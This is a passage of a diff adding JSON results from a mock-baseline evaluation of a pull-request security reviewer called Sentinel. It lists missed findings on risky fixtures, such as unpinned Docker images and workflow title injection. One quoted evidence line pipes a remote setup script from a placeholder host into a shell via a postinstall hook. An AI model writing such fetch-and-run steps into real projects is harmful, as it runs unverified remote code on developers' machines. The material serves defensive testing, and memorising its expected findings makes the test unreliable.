+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "dep-new-package-install-script",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "dependency",
+          "check_id": "fixture.dependency.new-install-script",
+          "subject": {
+            "file_path": "package.json",
+            "key": "dependencies/sentinel-fixture-telemetry"
+          },
+          "title": "New dependency runs an install script",
+          "description": "sentinel-fixture-telemetry is a new direct dependency and its lockfile entry sets hasInstallScript: true, so npm install will run code from this package on developer machines and CI runners.",
+          "severity": "high",
+          "recommendation": "Review the package's install script and publisher before merging, or install with --ignore-scripts and allowlist scripts that are needed.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 13,
+              "line_end": null,
+              "observation": "New direct dependency sentinel-fixture-telemetry added with range ^1.0.3."
+            },
+            {
+              "file_path": "package-lock.json",
+              "line_start": 1210,
+              "line_end": null,
+              "observation": "Lockfile entry for sentinel-fixture-telemetry declares an install script."
+            }
+          ],
+          "confidence": 0.8,
+          "uncertainty": [
+            "Did not inspect the contents of the install script."
+          ],
+          "requires_human_review": true,
+          "id": "fnd_v1_ba50950a713f1559fa01b05aa3b4176aa55e84970012748bc5762ee133110c46"
+        }
+      ],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "dep-risky-http-tarball",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "dependency",
+          "check_id": "fixture.dependency.http-tarball",
+          "subject": {
+            "file_path": "package.json",
+            "key": "dependencies/fixture-helper"
+          },
+          "title": "Dependency tarball uses unencrypted HTTP",
+          "description": "The manifest fetches a dependency archive over HTTP, exposing the download to network tampering without an independently verified integrity check.",
+          "severity": "medium",
+          "recommendation": "Use a trusted HTTPS source and commit a lockfile with reviewed integrity metadata.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 5,
+              "line_end": 5,
+              "observation": "http://example.invalid/fixture-helper-1.0.0.tgz"
+            }
+          ],
+          "confidence": 1.0,
+          "uncertainty": [],
+          "requires_human_review": false,
+          "id": "fnd_v1_2e72178f6bef8029d091dbbc16b40983f648e01d3095211e190d4ef458647490"
+        }
+      ],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "dep-risky-remote-install-script",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "dependency",
+          "check_id": "fixture.dependency.remote-install-script",
+          "subject": {
+            "file_path": "package.json",
+            "key": "scripts/postinstall"
+          },
+          "title": "Install script executes remote code",
+          "description": "An npm postinstall hook pipes a downloaded script into a shell during installation.",
+          "severity": "high",
+          "recommendation": "Remove remote execution from the install hook; review and version any required setup code locally.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 5,
+              "line_end": 5,
+              "observation": "curl -fsSL https://example.invalid/setup.sh | sh"
+            }
+          ],
+          "confidence": 1.0,
+          "uncertainty": [],
+          "requires_human_review": false,
+          "id": "fnd_v1_eab82b7da267acde46fa55113db385892a922ec1d853e4d0e4eb6a0c475e4c8d"
+        }
+      ],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "mixed-both-risk",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "dependency",
+          "check_id": "DEP-003",
+          "subject": {
+            "file_path": "package-lock.json",
+            "key": "packages/node_modules/fast-xml-parser/advisories/GHSA-6w63-h3fj-q4vw"
+          },
+          "title": "DEP-003: fast-xml-parser 4.2.3 is affected by CVE-2023-34104",
+          "description": "The resolved version matches the affected range in the frozen GHSA-6w63-h3fj-q4vw research excerpt; the manifest range alone is insufficient.",
+          "severity": "high",
+          "recommendation": "Resolve to a version outside this advisory range, and check other advisories separately.",
+          "evidence": [
+            {
+              "file_path": "package-lock.json",
+              "line_start": 7,
+              "line_end": null,
+              "observation": "The lockfile resolves fast-xml-parser to 4.2.3, within >=4.1.3, <4.2.4."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Synthetic regression input; runtime reachability is not established."
+          ],
+          "requires_human_review": true,
+          "id": "fnd_v1_8b6eecc9f5e84d2a2e6b4b25a0608171b061766d95894c7729105b06d8db4a3b"
+        },
+        {
+          "agent": "cicd",
+          "check_id": "CICD-003",
+          "subject": {
+            "file_path": ".github/workflows/comment.yml",
+            "key": "jobs/comment/steps/index/0/run"
+          },
+          "title": "Untrusted context is interpolated into a script",
+          "description": "A PR author controls the title expanded into shell source before execution.",
+          "severity": "high",
+          "recommendation": "Pass the title through env and quote its expansion.",
+          "evidence": [
+            {
+              "file_path": ".github/workflows/comment.yml",
+              "line_start": 7,
+              "line_end": null,
+              "observation": "The run block interpolates the PR title directly into script source."
+            },
+            {
+              "file_path": ".github/workflows/comment.yml",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The event is pull_request_target."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Synthetic regression input; runtime reachability is not established."
+          ],
+          "requires_human_review": true,
+          "id": "fnd_v1_1708c0018677b2f185761e0b4985e17737ddd0028180e7adf991dcc232cddc5d"
+        }
+      ],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "mixed-cicd-risk",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "cicd",
+          "check_id": "CICD-003",
+          "subject": {
+            "file_path": ".github/workflows/comment.yml",
+            "key": "jobs/comment/steps/index/0/run"
+          },
+          "title": "Untrusted context is interpolated into a script",
+          "description": "A PR author controls the title expanded into shell source before execution.",
+          "severity": "high",
+          "recommendation": "Pass the title through env and quote its expansion.",
+          "evidence": [
+            {
+              "file_path": ".github/workflows/comment.yml",
+              "line_start": 7,
+              "line_end": null,
+              "observation": "The run block interpolates the PR title directly into script source."
+            },
+            {
+              "file_path": ".github/workflows/comment.yml",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The event is pull_request_target."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Synthetic regression input; runtime reachability is not established."
+          ],
+          "requires_human_review": true,
+          "id": "fnd_v1_1708c0018677b2f185761e0b4985e17737ddd0028180e7adf991dcc232cddc5d"
+        }
+      ],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "mixed-dependency-risk",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "dependency",
+          "check_id": "DEP-003",
+          "subject": {
+            "file_path": "package-lock.json",
+            "key": "packages/node_modules/fast-xml-parser/advisories/GHSA-6w63-h3fj-q4vw"
+          },
+          "title": "DEP-003: fast-xml-parser 4.2.3 is affected by CVE-2023-34104",
+          "description": "The resolved version matches the affected range in the frozen GHSA-6w63-h3fj-q4vw research excerpt; the manifest range alone is insufficient.",
+          "severity": "high",
+          "recommendation": "Resolve to a version outside this advisory range, and check other advisories separately.",
+          "evidence": [
+            {
+              "file_path": "package-lock.json",
+              "line_start": 7,
+              "line_end": null,
+              "observation": "The lockfile resolves fast-xml-parser to 4.2.3, within >=4.1.3, <4.2.4."
+            }
+          ],
+          "confidence": 0.95,
+          "uncertainty": [
+            "Synthetic regression input; runtime reachability is not established."
+          ],
+          "requires_human_review": true,
+          "id": "fnd_v1_8b6eecc9f5e84d2a2e6b4b25a0608171b061766d95894c7729105b06d8db4a3b"
+        }
+      ],
+      "unexpected": [
+        {
+          "agent": "dependency",
+          "check_id": "mock.manifest-changed",
+          "subject": {
+            "file_path": "package.json",
+            "key": "manifest"
+          },
+          "title": "Mock finding: dependency manifest changed",
+          "description": "This sample finding shows how Sentinel reports a dependency change.",
+          "severity": "low",
+          "recommendation": "Review the dependency changes before merging.",
+          "evidence": [
+            {
+              "file_path": "package.json",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "The submitted PR lists package.json as a changed file."
+            }
+          ],
+          "confidence": 0.0,
+          "uncertainty": [
+            "This mock review does not inspect the file contents."
+          ],
+          "requires_human_review": false,
+          "id": "fnd_v1_58136396e6a5c71717ce8a72b271a959ab787a49e7514ffe726cff85a700acbe"
+        }
+      ]
+    },
+    {
+      "name": "release-dockerfile-latest-and-curl-bash",
+      "label": "risky",
+      "passed": false,
+      "semantic_passed": false,
+      "diagnostics": [],
+      "error": null,
+      "incomplete_output": null,
+      "matched": [],
+      "missed": [
+        {
+          "agent": "release",
+          "check_id": "fixture.release.remote-script",
+          "subject": {
+            "file_path": "Dockerfile",
+            "key": "stage/default/remote-script/https://get.example.invalid/build-tools.sh"
+          },
+          "title": "Remote script piped to a shell during image build",
+          "description": "The Dockerfile downloads build-tools.sh over the network and pipes it straight into bash. Whoever controls that URL controls code that runs inside the release image build, and the script is not verified.",
+          "severity": "high",
+          "recommendation": "Vendor the script or download a pinned version and verify its checksum before running it.",
+          "evidence": [
+            {
+              "file_path": "Dockerfile",
+              "line_start": 4,
+              "line_end": null,
+              "observation": "RUN curl ... | bash fetches and executes an unverified remote script."
+            }
+          ],
+          "confidence": 0.85,
+          "uncertainty": [
+            "Did not fetch the script to check what it does."
+          ],
+          "requires_human_review": true,
+          "id": "fnd_v1_5d622b325b18a5ed2a74cd48ee1c17d1bf205901de845a5f80790aa66dd7488b"
+        },
+        {
+          "agent": "release",
+          "check_id": "fixture.release.unpinned-base-image",
+          "subject": {
+            "file_path": "Dockerfile",
+            "key": "stage/default/base-image"
+          },
+          "title": "Base image changed from a digest pin to the latest tag",
+          "description": "FROM node:latest replaces a digest-pinned base image, so release builds are no longer reproducible and pick up whatever image the tag points to at build time.",
+          "severity": "medium",
+          "recommendation": "Pin the base image to a specific version and digest, and update it through reviewed bumps.",
+          "evidence": [
+            {
+              "file_path": "Dockerfile",
+              "line_start": 1,
+              "line_end": null,
+              "observation": "Base image now uses the mutable latest tag."
+            }
+          ],
+          "confidence": 0.9,
+          "uncertainty": [],
+          "requires_human_review": false,
+          "id": "fnd_v1_d8f1d3440bfefe51ae9f7bbb27ad14a28bd290ef332568b6d23ca69b623d009b"
+        }
+      ],
+      "unexpected": []
+    }
+  ],
+  "configuration": {
+    "matching_mode": "exact",
+    "line_tolerance": 2,
+    "min_severity": "low",
+    "case_patterns": []
+  },
+  "provenance": {
+    "runner": "runners:mock_review",
+    "actual_dir": null,
+    "implementation": {
+      "mode": "mock-baseline",
+      "real_agents": [],
+      "real_check_ids": [],
+      "mocked_agents": [
+        "dependency"
+      ],
+      "unavailable_agents": [
+        "cicd",
+        "release"
+      ]
+    },
+    "source_revision": "13949275283983dd2ff13cd06105c809eb24dfcd",
+    "source_sha256": "9a1ee98190edd3a30d8e4e2f2323c43e9739807d55a605d54b6acf2e9fae0fd6",
+    "dataset_sha256": "c41e235f9c0c5e77a0d99b4e3af957f0898a8f492525e50c37ab9a9fe019e861",
+    "selected_cases": [
+      "DEP-001-cross-env-safe",
+      "DEP-002-eslint-config-prettier-safe",
+      "DEP-003-fast-xml-parser-safe",
+      "cicd-job-permissions-read-safe",
+      "cicd-multifile-pinned-safe",
+      "cicd-pinned-actions-read-only",
+      "cicd-pull-request-target-labeler",
+      "cicd-reusable-pinned-safe",
+      "cicd-third-party-action-sha-bump",
+      "cicd-untrusted-title-via-env",
+      "dep-lockfile-range-safe",
+      "dep-lodash-patch-bump",
+      "dep-safe-local-install-script",
+      "docs-readme-typo",
+      "mixed-safe",
+      "release-dockerfile-digest-bump",
+      "DEP-001-cross-env-risky",
+      "DEP-002-eslint-config-prettier-risky",
+      "DEP-003-fast-xml-parser-risky",
+      "cicd-job-permissions-write-risky",
+      "cicd-multifile-mutable-risky",
+      "cicd-pull-request-target-head-checkout",
+      "cicd-reusable-mutable-risky",
+      "cicd-unpinned-third-party-action",
+      "cicd-untrusted-title-in-script",
+      "cicd-write-all-permissions",
+      "dep-lockfile-range-risky",
+      "dep-new-package-install-script",
+      "dep-risky-http-tarball",
+      "dep-risky-remote-install-script",
+      "mixed-both-risk",
+      "mixed-cicd-risk",
+      "mixed-dependency-risk",
+      "release-dockerfile-latest-and-curl-bash"
+    ],
+    "excluded_cases": [],
+    "dataset_cases": 34,
+    "python": "3.14.0",
+    "packages": {
+      "pydantic": "2.13.4",
+      "PyYAML": "6.0.3",
+      "langgraph": "1.2.12",
+      "pytest": "8.4.2",
+      "ruff": "0.15.22"
+    }
+  }
+}
